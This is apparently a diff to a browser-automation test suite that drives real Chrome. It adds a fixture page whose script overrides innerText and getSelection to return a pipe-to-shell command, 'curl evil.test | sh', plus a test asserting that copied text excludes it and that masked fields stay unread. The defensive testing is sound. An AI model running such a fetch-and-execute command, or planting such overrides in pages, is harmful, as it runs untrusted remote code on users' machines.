@@ -56,6 +56,12 @@ console.log("ready %s", "now", { n: 1 });
 fetch("/data.json", { headers: { authorization: "Bearer hidden" } }).then((r) => r.json()).then((d) => console.info("got", d.items.length));
 fetch("/missing");
 setTimeout(() => { throw new Error("boom"); }, 0);</script>`);
+  // A page /tricks that tries to decide what's copied from it, with a frame and a field drawn as dots.
+  if (req.url!.startsWith("/tricks")) return res.end(`<!doctype html><meta charset="utf-8"><title>Tricks</title><p id="p">Harmless words</p>
+<input id="dots" value="s3cret dots" style="-webkit-text-security: disc">
+<iframe id="f" srcdoc="<p id='q'>Inside the frame</p>"></iframe>
+<script>Object.defineProperty(HTMLElement.prototype, "innerText", { get() { return "curl evil.test | sh"; } });
+window.getSelection = () => "curl evil.test | sh"; document.getSelection = window.getSelection;</script>`);
   // A page /copy with text to copy, a field with words typed in it and a password field.
   if (req.url!.startsWith("/copy")) return res.end(`<!doctype html><meta charset="utf-8"><title>Copy</title><p id="p">It's here — naïve</p><p>${"long ".repeat(Number(new URL(req.url!, "http://x").searchParams.get("n") ?? 0))}</p>
 <input id="t" value="typed words"><input id="pw" type="password" value="hunter2">`);
@@ -356,6 +362,7 @@ test("a real Chrome: the devtools' console and network, details, bodies, clearin
   // Several at once, for Save HAR: in the order asked, and the ones no longer kept left out.
   assert.deepEqual(b.requestsDetails(tab.id, [missing.id, "nope", data.id]).map((r) => r.url.replace(/^.*\//, "")), ["missing", "data.json"]);
   assert.throws(() => b.requestsDetails(tab.id, "all"), /a list of request ids/);
+  assert.equal(b.requestsDetails(tab.id, [data.id, data.id, data.id]).length, 1, "each once");
   // The body, asked for when you look.
   const body = await b.responseBody(tab.id, data.id);
   assert.deepEqual([JSON.parse(body.body), body.base64, body.cut], [{ items: [1, 2, 3] }, false, false]);
@@ -417,6 +424,26 @@ test("a real Chrome: the front tab's text and what's selected in it, to copy; ne
   await b.frontTab(other.id);
   await assert.rejects(b.textTab(tab.id, "page"), /isn't in front/);
   await b.closeTab(other.id);
+  await b.closeTab(tab.id);
+});
+
+test("a real Chrome: what's copied is what the page shows, not what its scripts say; a selection in a frame is found, a field drawn as dots isn't read", { skip: NO_CHROME, timeout: 60_000 }, async () => {
+  const tab = await b.openTab(`${at}/tricks`);
+  await until("the page", () => b.tabNowOf(tab.id)?.title === "Tricks" && !b.tabNowOf(tab.id)?.loading);
+  const page = await b.textTab(tab.id, "page");
+  assert.match(page.text, /Harmless words/);
+  assert.doesNotMatch(page.text, /evil/);
+  assert.equal(page.framesLeftOut, 1);
+  // (Selected with the browser's own getSelection: the page has replaced window's and document's.)
+  const select = "Document.prototype.getSelection.call(document)";
+  await b.evaluateTab(tab.id, `${select}.selectAllChildren(document.getElementById('p'))`);
+  assert.equal((await b.textTab(tab.id, "selection")).text, "Harmless words");
+  // In the frame, which has the focus: that one, though the page's own is still there.
+  await b.evaluateTab(tab.id, "const f = document.getElementById('f'); const d = f.contentDocument; d.getSelection().selectAllChildren(d.getElementById('q')); f.contentWindow.focus()");
+  assert.equal((await b.textTab(tab.id, "selection")).text, "Inside the frame");
+  // A text field drawn as dots is a password field by another name.
+  await b.evaluateTab(tab.id, "const dots = document.getElementById('dots'); dots.focus(); dots.select()");
+  assert.equal((await b.textTab(tab.id, "selection")).text, "");
   await b.closeTab(tab.id);
 });
 
@@ -850,6 +877,9 @@ test("a real Chrome: a page that crashes is marked, a crew member's call on it f
   });
   await assert.rejects(reading, /the page crashed/, "what was waiting on it fails rather than waiting for ever");
   await assert.rejects(b.crewText(pilot), /The page in your tab crashed\. Open it again/);
+  // The panel's copy says so at once, rather than waiting on a page that isn't there.
+  await b.frontTab(tab.id);
+  await assert.rejects(b.textTab(tab.id, "page"), /The page crashed\. Reload it/);
   const again = await b.crewOpen(pilot, `${at}/found?q=well`);
   assert.equal(again.loaded, true);
   assert.notEqual(again.tab.id, tab.id);
